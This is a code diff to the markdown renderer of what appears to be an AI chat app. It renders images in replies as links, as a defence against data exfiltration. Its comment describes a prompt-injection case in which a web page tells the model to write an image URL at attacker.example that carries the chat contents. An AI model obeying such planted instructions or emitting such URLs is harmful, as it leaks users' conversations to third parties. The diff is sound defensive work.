@@ -13,7 +13,26 @@ import FileCard from './FileCard'
  * reply is on screen -- the app shell can paint first.
  */
 export default function MarkdownText({ text }: { text: string }) {
-  return <Markdown remarkPlugins={[remarkGfm]} components={{ pre: CodeBlock }}>{text}</Markdown>
+  return <Markdown remarkPlugins={[remarkGfm]} components={{ pre: CodeBlock, img: ImageLink }}>{text}</Markdown>
+}
+
+/**
+ * An image in a reply, shown as a link instead of loaded. A page the model
+ * read can tell it to write ![](https://attacker.example/?d=<the chat>), and
+ * loading that image would send the chat there with no tool call to approve
+ * (OWASP LLM02). As a link, nothing leaves until you choose to open it, and
+ * the address is in plain sight. The Content-Security-Policy in
+ * vite.config.ts refuses other sites' images as a second line.
+ */
+function ImageLink({ src, alt }: { src?: string | Blob; alt?: string }) {
+  const href = typeof src === 'string' ? src : ''
+  const label = alt?.trim() || 'image'
+  if (!href) return <span className="image-link">[{label}]</span>
+  return (
+    <a className="image-link" href={href} target="_blank" rel="noopener noreferrer nofollow" title={href}>
+      [image: {label}]
+    </a>
+  )
 }
 
 /** A fenced block's language tag, file-name meta and text, read from the hast node react-markdown hands a custom <pre>. */
